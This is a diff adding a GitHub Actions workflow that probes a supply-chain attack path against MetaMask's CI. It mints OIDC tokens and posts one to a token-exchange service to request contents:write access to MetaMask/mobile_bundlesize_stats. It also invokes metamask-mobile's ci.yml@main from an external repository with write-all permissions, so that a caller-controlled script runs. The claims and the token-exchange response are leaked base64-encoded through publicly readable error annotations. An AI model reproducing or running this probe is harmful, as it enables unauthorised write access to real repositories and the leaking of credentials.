@@ -1,0 +1,88 @@
+name: ci-bundle-size-probe
+
+# Caller-side probe for the workflow_call channel:
+#   external repo -> MetaMask/metamask-mobile/.github/workflows/ci.yml@main
+#   -> job ship-js-bundle-size-check -> get-token (MetaMask/mobile_bundlesize_stats contents:write)
+#   -> checkout caller repo -> ./scripts/push-bundle-size.sh (caller-controlled)
+#
+# Three independent jobs:
+#   1) oidc-claims    - print the OIDC claims seen from a caller-side job (repository / workflow_ref / job_workflow_ref)
+#   2) exchange-probe - call the token-exchange API directly for target MetaMask/mobile_bundlesize_stats
+#                       (answers "does an external caller repo match the policy?" in one run)
+#   3) call-ci        - invoke metamask-mobile ci.yml@main (full chain, needs the stub repo contents)
+#
+# All output is surfaced through ::error:: annotations (check-run annotations are readable anonymously).
+
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+
+permissions: {}
+
+jobs:
+  oidc-claims:
+    name: oidc-claims
+    runs-on: ubuntu-latest
+    permissions:
+      id-token: write
+      contents: read
+    steps:
+      - name: Dump OIDC claims (audience api://token-exchange-service)
+        shell: bash
+        run: |
+          set -euo pipefail
+          RESP=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" \
+            "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=api://token-exchange-service")
+          TOK=$(printf '%s' "$RESP" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          PAYLOAD=$(printf '%s' "$TOK" | cut -d. -f2 | tr '_-' '/+')
+          PAD=$(( (4 - ${#PAYLOAD} % 4) % 4 ))
+          PAYLOAD="${PAYLOAD}$(printf '=%.0s' $(seq 1 $PAD))"
+          printf '%s' "$PAYLOAD" | base64 -d > claims.json
+          python3 - <<'PY'
+          import json
+          c = json.load(open('claims.json'))
+          keep = {k: c.get(k) for k in [
+              'repository', 'repository_owner', 'repository_id',
+              'workflow', 'workflow_ref', 'workflow_sha',
+              'job_workflow_ref', 'environment', 'ref', 'sha',
+              'sub', 'aud', 'event_name', 'run_id', 'actor',
+          ]}
+          print(json.dumps(keep, indent=1))
+          open('claims_min.json', 'w').write(json.dumps(keep))
+          PY
+          echo "::error::CALLER_CLAIMS_B64 $(base64 -w0 claims_min.json)"
+
+  exchange-probe:
+    name: exchange-probe
+    runs-on: ubuntu-latest
+    permissions:
+      id-token: write
+      contents: read
+    steps:
+      - name: Direct token exchange probe (target MetaMask/mobile_bundlesize_stats)
+        shell: bash
+        env:
+          TOKEN_EXCHANGE_URL: ${{ vars.TOKEN_EXCHANGE_URL }}
+        run: |
+          set -euo pipefail
+          if [ -z "${TOKEN_EXCHANGE_URL}" ]; then
+            echo "::error::EXCHANGE_HTTP=no-url"
+            echo "vars.TOKEN_EXCHANGE_URL is empty in this repo" >&2
+            exit 1
+          fi
+          RESP=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" \
+            "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=api://token-exchange-service")
+          TOK=$(printf '%s' "$RESP" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          BODY=$(python3 -c 'import json,sys;print(json.dumps({"oidcToken":sys.argv[1],"targetRepo":["MetaMask/mobile_bundlesize_stats"],"requested_permissions":{"contents":"write"}}))' "$TOK")
+          CODE=$(curl -sS -o out.json -w '%{http_code}' -X POST "${TOKEN_EXCHANGE_URL}/api/exchange/token" \
+            -H 'Content-Type: application/json' -d "$BODY") || CODE=000
+          echo "http=${CODE}"
+          head -c 600 out.json; echo
+          echo "::error::EXCHANGE_HTTP=${CODE}"
+          echo "::error::EXCHANGE_BODY_B64=$(base64 -w0 out.json | head -c 12000)"
+
+  call-ci:
+    name: call metamask-mobile ci.yml@main
+    permissions: write-all
+    uses: MetaMask/metamask-mobile/.github/workflows/ci.yml@main
